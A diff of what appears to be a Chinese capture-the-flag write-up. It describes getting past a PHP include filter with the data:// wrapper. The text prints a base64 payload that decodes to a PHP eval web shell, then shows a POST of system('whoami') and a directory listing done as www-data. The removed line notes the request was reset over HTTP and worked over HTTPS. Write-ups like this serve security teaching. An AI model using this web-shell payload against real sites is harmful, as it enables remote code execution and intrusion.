@@ -46,7 +46,6 @@ date: 2026-12-20 18:40:00
 
 - URL 里的 `+` 会被 PHP 解析成空格，所以对 `file` 先用 `str_replace(' ', '+', ...)` 换回来，再用 `substr($file, 25)` 跳过前 25 个字符（`data://text/plain;base64,` 正好 25 位），base64 解码后跟 `$cmd` 不一样就 `die("blocked")`
 - 传的是参数，没有往文件里写的函数，`include` 的也是我们的参数，所以用 `data` 伪协议：`file=data://text/plain;base64,PD9waHAgQGV2YWwoJF9QT1NUWydjbWQnXSk7ID8+`，POST `cmd=system('whoami');`
-- HTTP 下带 `data://` 的请求会直接被重置连接（不是火绒，关了也一样），换 HTTPS 才成功
 - 执行 `whoami` 发现当前是 `www-data` 最低权限，再 `ls ../` 目录穿越收集信息
 
 ![data 伪协议与 whoami](05-whoami-lowpriv.png)
